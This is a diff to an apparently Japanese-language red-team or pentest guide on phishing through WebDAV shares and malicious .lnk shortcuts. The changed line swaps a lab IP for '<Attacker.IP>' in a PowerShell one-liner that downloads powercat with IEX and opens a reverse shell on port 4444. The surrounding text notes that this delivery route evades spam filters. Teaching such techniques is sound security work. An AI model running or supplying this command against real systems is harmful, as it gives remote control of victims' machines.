@@ -162,7 +162,7 @@ Officeマクロに対するセキュリティ製品の検知やGPO（グルー�
 2. **第2段階（`.lnk` ショートカットの実行）**:
    WebDAV共有内に配置した悪意ある **`.lnk`** ショートカットファイル（例: `automatic_configuration.lnk`）を被害者にダブルクリックさせ、PowerShellリバースシェルを起動させます。直接Webリンクをメールで送る場合と異なり、`.lnk` のリンク先がスパムフィルターに事前解析されにくい利点があります。
    ```powershell
-   powershell.exe -c "IEX(New-Object System.Net.WebClient).DownloadString('http://192.168.119.3:8000/powercat.ps1');powercat -c 192.168.119.3 -p 4444 -e powershell"
+   powershell.exe -c "IEX(New-Object System.Net.WebClient).DownloadString('http://<Attacker.IP>:8000/powercat.ps1');powercat -c <Attacker.IP> -p 4444 -e powershell"
    ```
 
 ### 3.2. 攻撃者側インフラの構成と役割分担
